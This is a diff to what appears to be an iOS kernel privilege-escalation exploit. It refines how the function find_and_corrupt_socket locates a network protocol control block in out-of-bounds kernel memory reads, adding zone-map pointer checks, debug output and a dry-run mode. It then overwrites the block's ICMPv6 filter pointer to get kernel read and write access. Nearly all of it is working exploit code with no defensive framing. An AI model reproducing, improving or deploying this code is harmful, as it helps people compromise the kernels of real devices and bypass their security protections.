@@ -555,6 +555,19 @@ void darksword_restore_icmp6filt(void)
 	fflush(stdout);
 }
 
+/* The zone map on 22B83 runs 0xffffffdc........ - 0xffffffe2........; kernel
+ * __DATA sits at 0xfffffff0........, user memory at 0x0000000........ and
+ * 0x7ff........  A recycled page that happens to carry a plausible gencnt is
+ * otherwise indistinguishable from a PCB, and corrupting one is what turns a
+ * failed attempt into a kernel panic on the next free().  Every pointer we
+ * are about to trust has to fall inside the zone map. */
+static inline bool ax_kheap_ptr(uint64_t p)
+{
+	return p >= 0xffffffdc00000000ULL && p < 0xffffffe300000000ULL;
+}
+
+int gDryRunCandidates = 0;
+
 int find_and_corrupt_socket(mach_port_t memoryObject, mach_vm_offset_t seekingOffset, void *readBuffer, void *writeBuffer, NSMutableArray *targetInpGencntList, bool doRead)
 {
 	if (doRead) {
@@ -572,21 +585,32 @@ int find_and_corrupt_socket(mach_port_t memoryObject, mach_vm_offset_t seekingOf
 	// produced the 0x6c202c6f6e3a6e69 false positive).
 	uint64_t firstPcbId = socketPcbIds.firstObject.unsignedLongLongValue;
 	uint64_t lastPcbId = socketPcbIds.lastObject.unsignedLongLongValue;
+	int rejected = 0;
 	for (uint64_t off = 0; off + 0x200 <= OOB_SIZE; off += 8) {
 		uint64_t gencnt = *(uint64_t *)((uintptr_t)readBuffer + off + 0x78);
 		if (gencnt < firstPcbId || gencnt > lastPcbId) {
 			continue;
 		}
 		uint64_t sockPtr = *(uint64_t *)((uintptr_t)readBuffer + off + OFFSET_PCB_SOCKET);
-		if ((sockPtr & 0xFFFF000000000000ULL) != 0xFFFF000000000000ULL) {
+		uint64_t nextPcb = *(uint64_t *)((uintptr_t)readBuffer + off + 0x28);
+		uint64_t filt0 = *(uint64_t *)((uintptr_t)readBuffer + off + OFFSET_ICMP6FILT);
+		if (rejected < 12) {
+			printf("[d] cand off=%#llx gen=%#llx sock=%#llx next=%#llx filt=%#llx\n",
+			       off, gencnt, sockPtr, nextPcb, filt0);
+			rejected++;
+		}
+		if (!ax_kheap_ptr(sockPtr) || (sockPtr & 0xF) != 0) {
 			continue;
 		}
 		/* inp_list linkage: a real PCB points into the kernel heap.  Random
 		 * page contents that happen to carry a plausible gencnt and socket
 		 * pointer almost never do, and every false positive we accept costs
 		 * a corrupted filter pointer (i.e. a later panic). */
-		uint64_t nextPcb = *(uint64_t *)((uintptr_t)readBuffer + off + 0x28);
-		if ((nextPcb & 0xFFFF000000000000ULL) != 0xFFFF000000000000ULL) {
+		if (!ax_kheap_ptr(nextPcb) || (nextPcb & 0xF) != 0) {
+			continue;
+		}
+		/* inp6_icmp6filt is either NULL or an mbuf-sized kernel buffer. */
+		if (filt0 != 0 && !ax_kheap_ptr(filt0)) {
 			continue;
 		}
 		pcbStartOffset = off;
@@ -614,11 +638,15 @@ int find_and_corrupt_socket(mach_port_t memoryObject, mach_vm_offset_t seekingOf
 				continue;
 			}
 			uint64_t sockPtr = *(uint64_t *)((uintptr_t)readBuffer + cand + OFFSET_PCB_SOCKET);
-			if ((sockPtr & 0xFFFF000000000000ULL) != 0xFFFF000000000000ULL) {
+			if (!ax_kheap_ptr(sockPtr) || (sockPtr & 0xF) != 0) {
 				continue;
 			}
 			uint64_t nextPcb = *(uint64_t *)((uintptr_t)readBuffer + cand + 0x28);
-			if ((nextPcb & 0xFFFF000000000000ULL) != 0xFFFF000000000000ULL) {
+			if (!ax_kheap_ptr(nextPcb) || (nextPcb & 0xF) != 0) {
+				continue;
+			}
+			uint64_t filt0 = *(uint64_t *)((uintptr_t)readBuffer + cand + OFFSET_ICMP6FILT);
+			if (filt0 != 0 && !ax_kheap_ptr(filt0)) {
 				continue;
 			}
 			pcbStartOffset = cand;
@@ -644,8 +672,8 @@ int find_and_corrupt_socket(mach_port_t memoryObject, mach_vm_offset_t seekingOf
 				 * inp6_icmp6filt, which panics in copy_validate_kernel_addr
 				 * the moment getsockopt() reads it back. */
 				if (gencnt >= firstPcbId && gencnt <= lastPcbId &&
-				    (nextPcb & 0xFFFF000000000000ULL) == 0xFFFF000000000000ULL &&
-				    (sockPtr & 0xFFFF000000000000ULL) == 0xFFFF000000000000ULL) {
+				    ax_kheap_ptr(nextPcb) && (nextPcb & 0xF) == 0 &&
+				    ax_kheap_ptr(sockPtr) && (sockPtr & 0xF) == 0) {
 					targetFound = true;
 					break;
 				}
@@ -687,12 +715,19 @@ int find_and_corrupt_socket(mach_port_t memoryObject, mach_vm_offset_t seekingOf
 		printf("[+] icmp6Filter: %#llx\n", icmp6Filter);
 		/* Never let a user address become inp6_icmp6filt: getsockopt() copies
 		 * from it in kernel context and copyio panics on a non-kernel source. */
-		if ((inpListNextPointer & 0xFFFF000000000000ULL) != 0xFFFF000000000000ULL) {
-			printf("[-] candidate rejected: next %#llx is not a kernel pointer\n",
-			       inpListNextPointer);
+		if (!ax_kheap_ptr(inpListNextPointer) || (inpListNextPointer & 0xF) != 0 ||
+		    (icmp6Filter != 0 && !ax_kheap_ptr(icmp6Filter))) {
+			printf("[-] candidate rejected: next %#llx filt %#llx outside the zone map\n",
+			       inpListNextPointer, icmp6Filter);
 			return -1;
 		}
 		rwSocketPcb = inpListNextPointer;
+		if (getenv("AX_DRYRUN")) {
+			gDryRunCandidates++;
+			printf("[d] DRYRUN would corrupt pcb=%#llx next=%#llx filt=%#llx\n",
+			       inpListNextPointer + 0x20, inpListNextPointer, icmp6Filter);
+			return -1;
+		}
 		memcpy(writeBuffer, readBuffer, OOB_SIZE);
 		*(uint64_t *)((uintptr_t)writeBuffer + pcbStartOffset + OFFSET_ICMP6FILT) = inpListNextPointer + OFFSET_ICMP6FILT;
 		*(uint64_t *)((uintptr_t)writeBuffer + pcbStartOffset + OFFSET_ICMP6FILT + 8) = 0;
@@ -850,6 +885,12 @@ void pe_v1(void)
 			}
 			if (success == true) {
 				break;
+			}
+			if (getenv("AX_DRYRUN") && s + 1 == searchMappingNum) {
+				printf("[d] DRYRUN pass done: candidates=%d successReads=%d\n",
+				       gDryRunCandidates, successReadCount);
+				fflush(stdout);
+				exit(0);
 			}
 		}
 		sockets_release(socketPorts, socketPcbIds);
